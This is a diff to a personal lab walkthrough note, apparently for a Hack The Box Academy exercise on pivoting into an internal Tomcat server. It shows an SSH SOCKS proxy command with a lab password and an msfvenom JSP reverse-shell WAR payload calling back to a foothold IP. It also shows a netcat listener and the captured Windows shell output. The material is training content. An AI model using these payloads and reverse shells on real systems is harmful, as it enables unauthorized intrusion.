@@ -25,7 +25,9 @@ xfreerdp3 /v:10.129.244.10 /u:htb-student /p:HTB_@cademy_stdnt!
 systemctl start ssh
 
 # Our attack machine
-ssh htb-student@10.129.244.10
+# Im using port forwarding because i want to open my firefox from my machine
+# So its basically forwarding to my SOCKS5 proxy
+ssh -D 1080 htb-student@10.129.244.10
 ```
 
 - Once connected, we recon with [[Nmap]]
@@ -97,11 +99,13 @@ Nmap done: 1 IP address (1 host up) scanned in 60.59 seconds
 ---
 # Question 2
 
-- Visit the webpage with firefox from the foothold machine
+- Set your attack machine foxyproxy incase u didnt set it up yet and enable it
+
+![[Screenshot 2026-12-13 at 4.42.23 PM.png]]
+
+- Visit the webpage with firefox 
 
 ```bash
-firefox & 
-
 http://172.16.1.11:8080
 ```
 
@@ -116,6 +120,87 @@ http://172.16.1.11:8080
 - Once we in. Scroll down and we noticed a place for us to upload our payload.
 - A quick google on what language Apache Tomcat is written with will help us to decide what kind of payload we need to craft
 
+```bash
+msfvenom -p java/jsp_shell_reverse_tcp LHOST=172.16.1.5 LPORT=443 -f war > 2.war   
+
+# Incase you wondering why 172.16.1.5 its because this is the internal network ip address that we connect to other host
+# The ip address we RDP earlier is the machine ip address 
+```
+- To check the internal network ip address. Inside the foothold ssh
+
+```bash
+ip a
+
+# Example Output
+
+1: lo: <LOOPBACK,UP,LOWER_UP> mtu 65536 qdisc noqueue state UNKNOWN group default qlen 1000
+    link/loopback 00:00:00:00:00:00 brd 00:00:00:00:00:00
+    inet 127.0.0.1/8 scope host lo
+       valid_lft forever preferred_lft forever
+    inet6 ::1/128 scope host 
+       valid_lft forever preferred_lft forever
+2: ens192: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc mq state UP group default qlen 1000
+    link/ether a2:de:ad:df:32:aa brd ff:ff:ff:ff:ff:ff
+    altname enp11s0
+    inet 10.129.204.126/16 brd 10.129.255.255 scope global dynamic ens192
+       valid_lft 2948sec preferred_lft 2948sec
+    inet6 dead:beef::a0de:adff:fedf:32aa/64 scope global dynamic mngtmpaddr 
+       valid_lft 86400sec preferred_lft 14400sec
+    inet6 fe80::a0de:adff:fedf:32aa/64 scope link 
+       valid_lft forever preferred_lft forever
+3: ens224: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc mq state UP group default qlen 1000
+    link/ether a2:de:ad:5f:72:26 brd ff:ff:ff:ff:ff:ff
+    altname enp19s0
+    inet 172.16.1.5/23 brd 172.16.1.255 scope global ens224
+       valid_lft forever preferred_lft forever
+    inet6 fe80::a0de:adff:fe5f:7226/64 scope link 
+       valid_lft forever preferred_lft forever
+4: docker0: <NO-CARRIER,BROADCAST,MULTICAST,UP> mtu 1500 qdisc noqueue state DOWN group default 
+    link/ether 02:42:b4:30:be:0d brd ff:ff:ff:ff:ff:ff
+    inet 172.17.0.1/16 brd 172.17.255.255 scope global docker0
+       valid_lft forever preferred_lft forever
+
+```
+- ens192 is the one we rdp to ssh
+- ens224 is the internal network. The reason is because its in the same subnet with the other host. 
+- Now upload the .war file and start a listener from our ssh foothold
+
+```bash
+sudo nc -nlvp 443
+```
+
+![[Screenshot 2026-12-13 at 4.52.18 PM.png]]
+
+- Once you start a listener, visit the file you upload earlier and wait you getting the shell
+
+```bash
+[sudo] password for htb-student: 
+listening on [any] 443 ...
+channel 3: open failed: connect failed: Temporary failure in name resolution
+channel 4: open failed: connect failed: Temporary failure in name resolution
+connect to [172.16.1.5] from (UNKNOWN) [172.16.1.11] 49789
+Microsoft Windows [Version 10.0.17763.2114]
+(c) 2018 Microsoft Corporation. All rights reserved.
+
+C:\Program Files (x86)\Apache Software Foundation\Tomcat 10.0>
+C:\Program Files (x86)\Apache Software Foundation\Tomcat 10.0>cd \Shares
+cd \Shares
+
+C:\Shares>dir
+dir
+ Volume in drive C has no label.
+ Volume Serial Number is 2683-3D37
+
+ Directory of C:\Shares
+
+09/22/2021  12:22 PM    <DIR>          .
+09/22/2021  12:22 PM    <DIR>          ..
+09/22/2021  12:24 PM    <DIR>          dev-share
+               0 File(s)              0 bytes
+               3 Dir(s)  26,683,162,624 bytes free
+
+```
+- Change directories to Shares and u will get your answer
 
 ---
 # Question 3
